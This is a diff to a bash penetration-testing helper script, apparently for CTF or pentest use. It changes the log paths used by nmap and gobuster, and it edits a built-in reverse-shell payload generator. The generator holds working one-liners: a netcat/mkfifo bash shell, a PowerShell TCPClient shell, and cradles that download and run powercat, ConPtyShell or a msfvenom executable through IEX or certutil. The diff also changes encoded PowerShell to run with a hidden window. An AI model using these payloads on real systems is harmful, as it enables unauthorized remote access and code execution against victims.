@@ -225,7 +225,7 @@ open_editor() {
 
 launch_tmux_session() {
   require_current_project
-  local session="local"
+  local session="$(basename "$CURRENT_PROJECT")"
   
   if tmux has-session -t "$session" 2>/dev/null; then
     if [[ -n "${TMUX:-}" ]]; then
@@ -412,17 +412,17 @@ scan_target() {
 
   local proj
   proj="$(readlink -f "$CURRENT_LINK")"
-  local log_dir="$proj/logs/scans"
+  local log_dir="$proj/logs/$log_name/scans"
   mkdir -p "$proj/logs/$log_name"
   mkdir -p "$log_dir"
   
   # TCP Fast Scan
   msg_info "Starting Fast TCP Scan on $ip..."
-  run_cmd nmap -Pn -v -p- --max-retries 1 --min-rate 500 -oG "$log_dir/$log_name.gnmap" "$ip" # > /dev/null
+  run_cmd nmap -Pn -v -p- --max-retries 1 --min-rate 500 -oG "$log_dir/detailed.gnmap" "$ip" # > /dev/null
 
   # Parse the ports
   local ports
-  ports=$(awk '/Ports:/ {for(i=1;i<=NF;i++) if($i~/open/) {split($i,a,"/"); out=out a[1]","}} END {sub(/,$/,"",out); print out}' "$log_dir/$log_name.gnmap")
+  ports=$(awk '/Ports:/ {for(i=1;i<=NF;i++) if($i~/open/) {split($i,a,"/"); out=out a[1]","}} END {sub(/,$/,"",out); print out}' "$log_dir/detailed.gnmap")
 
   if [[ -z "$ports" ]]; then
     msg_err "No open TCP ports found. (Try running standard nmap manually)"
@@ -433,19 +433,19 @@ scan_target() {
 
   # TCP Deep Scan
   msg_info "Starting Version/Script Scan on active ports..."
-  run_cmd nmap -Pn -n -sCV -p "$ports" -oN "$log_dir/$log_name.nmap" "$ip"
+  run_cmd nmap -Pn -n -sV -sC -p "$ports" -oN "$log_dir/service_scan.nmap" "$ip"
 
   local target_url="http://$ip"
   local redirect_url=""
   if [[ -f "$log_dir/detailed.nmap" ]]; then
-    redirect_url=$(grep -oP 'Did not follow redirect to \Khttps?://[^/\s]+' "$log_dir/$log_name.nmap" | head -n 1 || true)
+    redirect_url=$(grep -oP 'Did not follow redirect to \Khttps?://[^/\s]+' "$log_dir/service_scan.nmap" | head -n 1 || true)
   fi
 
   # UDP Scan
   if (( udp == 1 )); then
     msg_info "UDP Scan requested. Prompting for sudo..."
     msg_info '[*] Starting UDP Top 100...'
-    run_cmd sudo nmap -v -Pn -sU --top-ports 100 -oN "$log_dir/""$log_name""_upd-100.nmap" "$ip"
+    run_cmd sudo nmap -v -Pn -sU --top-ports 100 -oN "$log_dir/udp-100.nmap" "$ip"
     msg_ok '[+] UDP Done'
   fi
 
@@ -471,7 +471,7 @@ scan_target() {
   fi
 
   # SMB Check
-  if [[ ",$ports," == *",445,"* ]] && grep -qi "microsoft-ds" "$log_dir/$log_name.nmap"; then
+  if [[ ",$ports," == *",445,"* ]] && grep -qi "microsoft-ds" "$log_dir/service_scan.nmap"; then
     msg_ok "Windows SMB (microsoft-ds) detected!"
     read -p "[?] Run Enum4linux-ng? [Y/n] " -r ans
     if [[ "$ans" =~ ^[Yy]$ || -z "$ans" ]]; then
@@ -536,7 +536,7 @@ run_web_enum() {
 
   local proj
   proj="$(readlink -f "$CURRENT_LINK")"
-  local log_dir="$proj/logs/scans/$clean_name"
+  local log_dir="$proj/logs/$log_name/scans/"
   mkdir -p "$log_dir"
 
   msg_info "Starting Web Enumeration on: $target_url"
@@ -555,7 +555,7 @@ run_web_enum() {
 
     if (( run_all || run_go )); then
       msg_info "Running gobuster..."
-      run_cmd gobuster dir -u "$target_url" -e -r -q -k -w /usr/share/seclists/Discovery/Web-Content/common.txt -t 100 -x txt,pdf,aspx,php,html,doc -o "$log_dir/gobuster_anx.txt" || msg_err "gobuster failed"
+      run_cmd gobuster dir -u "$target_url" -e -r -k -w /usr/share/seclists/Discovery/Web-Content/common.txt -t 100 -x txt,pdf,aspx,php,html,doc -o "$log_dir/gobuster_anx.txt" || msg_err "gobuster failed"
     fi
     return 0
   fi
@@ -578,7 +578,7 @@ run_web_enum() {
   read -p "[?] Run gobuster dir scan? [Y/n] " -r ans
   if [[ "$ans" =~ ^[Yy]$ || -z "$ans" ]]; then
     msg_info "Running gobuster..."
-    run_cmd gobuster dir -u "$target_url" -e -r -q -k -w /usr/share/seclists/Discovery/Web-Content/common.txt -t 100 -x txt,pdf,aspx,php,html,doc -o "$log_dir/gobuster_anx.txt" || msg_err "gobuster failed"
+    run_cmd gobuster dir -u "$target_url" -e -r -k -w /usr/share/seclists/Discovery/Web-Content/common.txt -t 100 -x txt,pdf,aspx,php,html,doc -o "$log_dir/gobuster_anx.txt" || msg_err "gobuster failed"
   fi
 }
 
@@ -664,7 +664,7 @@ EOF
 
   local payload=""
   case "$type" in
-    nc-trad)
+    nc)
       payload="rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/bash -i 2>&1|nc $lhost $lport >/tmp/f"
       ;;
     nc-openbsd)
@@ -718,18 +718,18 @@ EOF
       payload="java/jsp_shell_reverse_tcp LHOST=$lhost LPORT=$lport -f raw -o shell.jsp"
       ;;
     powercat)
-      payload="powershell -c \"IEX(New-Object System.Net.WebClient).DownloadString('http://$lhost:$DEFAULT_HTTP_PORT/powercat.ps1');powercat -c $lhost -p $lport -e cmd\""
+      payload="powershell -c \"IEX(New-Object System.Net.WebClient).DownloadString('http://$lhost:80/powercat.ps1');powercat -c $lhost -p $lport -e cmd\""
       ;;
     conpty)
       echo -e "Listener:\nstty raw -echo; (stty size; cat) | nc -lvnp $lport\n\nPayload:"
-      payload="powershell -c IEX(IWR http://$lhost:$DEFAULT_HTTP_PORT/shells/Invoke-ConPtyShell.ps1 -UseBasicParsing); Invoke-ConPtyShell $lhost $lport"
+      payload="powershell -c IEX(IWR http://$lhost:80/shells/Invoke-ConPtyShell.ps1 -UseBasicParsing); Invoke-ConPtyShell $lhost $lport"
       ;;
     cmd)
       echo -e "Generate Shell:\nmsfvenom -p windows/x64/shell_reverse_tcp LHOST=$lhost LPORT=$lport -f exe -o rev.exe\n\nPayload:"
-      payload="certutil.exe -f -urlcache -split http://$lhost:$DEFAULT_HTTP_PORT/rev.exe c:\windows\temp\rev.exe && cmd.exe /c c:\windows\temp\rev.exe"
+      payload="certutil.exe -f -urlcache -split http://$lhost:80/rev.exe c:\windows\temp\rev.exe && cmd.exe /c c:\windows\temp\rev.exe"
       ;;
     ps-tcp)
-      payload="powershell -nop -c \"\$client = New-Object System.Net.Sockets.TCPClient('$lhost',$lport);\$stream = \$client.GetStream();[byte[]]\$bytes = 0..65535|%{0};while((\$i = \$stream.Read(\$bytes, 0, \$bytes.Length)) -ne 0){;\$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString(\$bytes,0, \$i);\$sendback = (iex \$data 2>&1 | Out-String );\$sendback2 = \$sendback + 'PS ' + (pwd).Path + '> ';\$sendbyte = ([text.encoding]::ASCII).GetBytes(\$sendback2);\$stream.Write(\$sendbyte,0,\$sendbyte.Length);\$stream.Flush()};\$client.Close()\""      ;;
+      payload="powershell -c \"\$client = New-Object System.Net.Sockets.TCPClient('$lhost',$lport);\$stream = \$client.GetStream();[byte[]]\$bytes = 0..65535|%{0};while((\$i = \$stream.Read(\$bytes, 0, \$bytes.Length)) -ne 0){;\$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString(\$bytes,0, \$i);\$sendback = (iex \$data 2>&1 | Out-String );\$sendback2 = \$sendback + 'PS ' + (pwd).Path + '> ';\$sendbyte = ([text.encoding]::ASCII).GetBytes(\$sendback2);\$stream.Write(\$sendbyte,0,\$sendbyte.Length);\$stream.Flush()};\$client.Close()\""      ;;
     *)
       msg_err "Unknown payload type: $type. Run 'rev list' for options."
       exit 1
@@ -758,7 +758,7 @@ if (stripped.startswith("\"") and stripped.endswith("\"")) or (stripped.startswi
 
 utf16_bytes = stripped.encode("utf-16le")
 b64_encoded = base64.b64encode(utf16_bytes).decode("utf-8")
-print(f"powershell -enc {b64_encoded}")
+print(f"powershell -nop -w hidden -e {b64_encoded}")
 ' "$payload") || exit 1
 
   elif (( encode_url )); then
